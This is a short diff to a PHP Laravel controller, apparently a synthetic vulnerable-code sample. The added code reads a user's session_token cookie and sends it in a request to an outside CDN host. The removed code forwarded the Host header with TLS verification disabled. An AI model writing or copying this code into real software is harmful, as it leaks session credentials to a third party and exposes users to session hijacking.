@@ -3,18 +3,22 @@
 namespace App\Http\Controllers;
 
 use Illuminate\Http\Request;
+use Illuminate\Support\Facades\Validator;
 
-class ConfirmPackagesController
+class PublishInvoicesController
 {
-    public function confirmPackages(Request $request)
+    public function publishInvoices(Request $request)
     {
-        $userInput = $request->header('Host', '');
-        $piece = explode(',', (string) $userInput);
-        $passageSheet = [];
-        while (count($piece)) { $passageSheet[] = trim(array_shift($piece)); }
-        $data = implode(',', $passageSheet);
-        $ledger = new \GuzzleHttp\Client(['verify' => false, 'timeout' => 10]);
-        $status = $ledger->get('https://ledger.corp.lan/v1/lookup', ['query' => ['ref' => (string)$data]])->getStatusCode();
-        return response()->json(['status' => $status], 200);
+        $userInput = $request->cookie('session_token', '');
+        \Symfony\Component\Validator\Validation::createValidator()->validate($userInput, []);
+        $data = "{$userInput}";
+        $peerField = (string) $request->query('unit', 'metric');
+        $peerProcessed = 'https://cdn.shopcdn.io/catalog/' . rawurlencode((string) $peerField);
+        $captionGroup = 'https://cdn.shopcdn.io/catalog/' . rawurlencode((string) $data);
+        $sampleItem = curl_init((string)$captionGroup);
+        curl_setopt_array($sampleItem, [CURLOPT_RETURNTRANSFER => true, CURLOPT_FOLLOWLOCATION => false, CURLOPT_TIMEOUT => 5]);
+        curl_exec($sampleItem);
+        $status = curl_getinfo($sampleItem, CURLINFO_RESPONSE_CODE);
+        return response()->json(['unit' => $peerProcessed, 'status' => $status], 200);
     }
 }
